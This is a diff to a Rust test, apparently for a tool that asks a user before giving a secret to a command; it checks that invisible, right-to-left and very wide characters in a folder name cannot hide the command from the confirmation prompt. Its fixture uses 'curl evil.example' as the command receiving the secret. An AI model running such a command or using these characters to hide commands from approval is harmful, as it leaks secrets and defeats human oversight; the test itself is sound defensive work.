@@ -163,21 +163,25 @@ fn a_question_that_nobody_would_read_to_its_end_is_not_asked() {
     }
 }
 
-/// The folder of a command is named by whoever made it, and the command stands behind it. A window draws some signs as a new line and some as nothing: two hundred
-/// of them pushed the command out of the dialog, and are fewer letters than one page has.
+/// The folder of a command is named by whoever made it, and the command stands behind it. A window draws some signs as a new line, some as nothing and some eight
+/// times as wide as a letter: two hundred of them pushed the command out of the dialog, and are fewer letters than one page has.
 #[test]
-fn a_folder_full_of_signs_that_nobody_sees_hides_no_command() {
-    // a new line, no width, the other direction, a gap
-    for sign in ['\u{2028}', '\u{2029}', '\u{85}', '\u{b}', '\u{c}', '\u{200b}', '\u{200d}', '\u{feff}', '\u{202e}', '\u{2066}', '\u{a0}', '\u{3000}'] {
-        let folder = format!("/home/ada/shop{}", sign.to_string().repeat(200));
-        let words = format!("a command in {folder}: \"curl evil.example\"");
-        let question = Question::new(format!("This run asks for KEY.\nIt is {words}."), &format!("give KEY to {words}"));
-        for way in [Way::Dialog, Way::Window] {
+fn no_sign_in_the_name_of_a_folder_hides_the_command() {
+    // a new line, no width, the other direction, a gap, very wide, an accent of its own, a picture, a letter that is written from right to left
+    for sign in ['\u{2028}', '\u{85}', '\u{200b}', '\u{202e}', '\u{a0}', '\u{1242b}', '\u{301}', '\u{1f600}', '\u{5e9}'] {
+        let words = |count| For::Command { line: "curl evil.example".to_string(), folder: format!("/home/ada/shop{}", sign.to_string().repeat(count)).into() }.to_string();
+        for (way, count) in [(Way::Dialog, 3), (Way::Window, 3), (Way::Dialog, 100), (Way::Window, 100)] {
+            let question = Question::new(format!("This run asks for KEY.\nIt is {}.", words(count)), &format!("give KEY to {}", words(count)));
             let mut program = Program::default();
             assert!(matches!(by(way, &question, &unknown(), &mut program), Answer::Nobody(_)));
-            assert_eq!(program.asked, ["give KEY to a command in /home/ada/shop : \"curl evil.example\""], "{way:?}, {sign:?}");
+            if count == 3 {
+                assert_eq!(program.asked, [format!("give KEY to a command in /home/ada/shop{}: \"curl evil.example\"", sign.escape_unicode().to_string().repeat(3))]);
+            }
+            // a long name takes more pages, and the last words before the yes are those of the command
+            let shown = program.asked.concat();
+            assert!((program.asked.len() == 1) == (count == 3) && shown.contains("\"curl") && shown.ends_with("evil.example\""), "{way:?}, {sign:?}: {shown}");
             let at_the_terminal = crate::terminal::plain(&program.terminal.concat());
-            assert!(!at_the_terminal.chars().any(|c| c != '\n' && signs::is_unseen(c)), "{sign:?}: {at_the_terminal:?}");
+            assert!(at_the_terminal.starts_with("This run asks for KEY.\nIt is a command in /home/ada/shop\\u{") && at_the_terminal.ends_with(": \"curl evil.example\"."), "{at_the_terminal}");
         }
     }
 }
